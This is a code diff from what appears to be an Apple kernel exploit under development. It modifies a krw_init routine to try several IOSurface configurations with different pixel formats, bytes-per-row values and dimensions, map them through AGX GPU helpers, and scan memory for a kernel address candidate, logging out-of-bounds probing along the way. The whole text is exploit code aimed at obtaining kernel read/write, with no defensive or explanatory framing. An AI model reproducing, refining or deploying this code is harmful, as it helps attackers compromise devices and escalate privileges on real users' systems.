@@ -221,13 +221,31 @@ static NSString *normal_xml(void) {
 }
 
 typedef struct {
+    const char *tag;
     int64_t width;
     int64_t height;
+    int64_t bpe;
     int64_t bytesPerRow;
+    int64_t pixelFormat;
 } surface_variant_t;
 
 static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode) {
     if (variantMode == 0) {
+        if (v.bytesPerRow > 0) {
+            return [NSString stringWithFormat:
+                    @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                    "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                    "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                    "<plist version=\"1.0\"><dict>"
+                    "<key>IOSurfaceWidth</key><integer>%lld</integer>"
+                    "<key>IOSurfaceHeight</key><integer>%lld</integer>"
+                    "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+                    "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
+                    "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
+                    "</dict></plist>\n",
+                    (long long)v.width, (long long)v.height,
+                    (long long)v.bpe, (long long)v.pixelFormat, (long long)v.bytesPerRow];
+        }
         return [NSString stringWithFormat:
                 @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
                 "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -235,11 +253,11 @@ static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode)
                 "<plist version=\"1.0\"><dict>"
                 "<key>IOSurfaceWidth</key><integer>%lld</integer>"
                 "<key>IOSurfaceHeight</key><integer>%lld</integer>"
-                "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-                "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-                "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
+                "<key>IOSurfaceBytesPerElement</key><integer>%lld</integer>"
+                "<key>IOSurfacePixelFormat</key><integer>%lld</integer>"
                 "</dict></plist>\n",
-                (long long)v.width, (long long)v.height, (long long)v.bytesPerRow];
+                (long long)v.width, (long long)v.height,
+                (long long)v.bpe, (long long)v.pixelFormat];
     }
     return normal_xml();
 }
@@ -1079,29 +1097,35 @@ int krw_init(void) {
     }
 
     surface_variant_t variants[] = {
-        { 64,  64,  4096 },
-        { 128, 128, 8192 },
-        { 256, 256, 16384 }
+        { "BGRA_64x64_4k",    64,   64,  4, 4096,  1111970369 },
+        { "BGRA_128x128_8k",  128,  128, 4, 8192,  1111970369 },
+        { "BGRA_256x256_16k", 256,  256, 4, 16384, 1111970369 },
+        { "RGBA_128x64_auto", 128,  64,  4, 0,     1380401751 },
+        { "RGBA_256x64_8k",   256,  64,  4, 8192,  1380401751 },
+        { "RAW8_256x16_auto", 256,  16,  1, 0,     1278226488 },
+        { "RAW8_512x32_4k",   512,  32,  1, 4096,  1278226488 },
+        { "ARGB_64x128_4k",   64,   128, 4, 4096,  1095911234 }
     };
     int activeVariantMode = 0;
     uint64_t foundKva = 0;
 
     for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
-        NSString *xml = build_surface_xml_variant(variants[i], activeVariantMode);
+        surface_variant_t var = variants[i];
+        NSString *xml = build_surface_xml_variant(var, activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
         if (!sid) {
-            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=0 vKr=0x%x",
-                         activeVariantMode, (long long)variants[i].width,
-                         (long long)variants[i].height, (long long)variants[i].bytesPerRow, vKr);
+            observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=0 vKr=0x%x",
+                         var.tag, activeVariantMode, (long long)var.width,
+                         (long long)var.height, (long long)var.bytesPerRow, vKr);
             continue;
         }
 
         IOSurfaceRef s = IOSurfaceLookup(sid);
         if (!s) {
-            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup basarisiz",
-                         activeVariantMode, (long long)variants[i].width,
-                         (long long)variants[i].height, (long long)variants[i].bytesPerRow, sid);
+            observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup basarisiz",
+                         var.tag, activeVariantMode, (long long)var.width,
+                         (long long)var.height, (long long)var.bytesPerRow, sid);
             continue;
         }
 
@@ -1118,9 +1142,9 @@ int krw_init(void) {
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
 
-        observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
-                     activeVariantMode, (long long)variants[i].width,
-                     (long long)variants[i].height, (long long)variants[i].bytesPerRow,
+        observer_log(@"[F1OOB:tag=%s:mode=%d:%lldx%lld:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
+                     var.tag, activeVariantMode, (long long)var.width,
+                     (long long)var.height, (long long)var.bytesPerRow,
                      sid, vKr, alloc, ga, span, mapKr);
 
         uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
@@ -1143,8 +1167,8 @@ int krw_init(void) {
             uint64_t gpuVal0 = raw_gpu_read64_on_buf(tmpBuf, 0, &rdOk);
             uint64_t cpuVal0 = 0;
             memcpy(&cpuVal0, base, sizeof(cpuVal0));
-            observer_log(@"[F1OOB:sid=%u] rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
-                         sid, rdOk ? 1 : 0, gpuVal0, cpuVal0);
+            observer_log(@"[F1OOB:sid=%u:tag=%s] rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
+                         sid, var.tag, rdOk ? 1 : 0, gpuVal0, cpuVal0);
 
             uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
             if (foundKva == 0 && scannedKva != 0) {
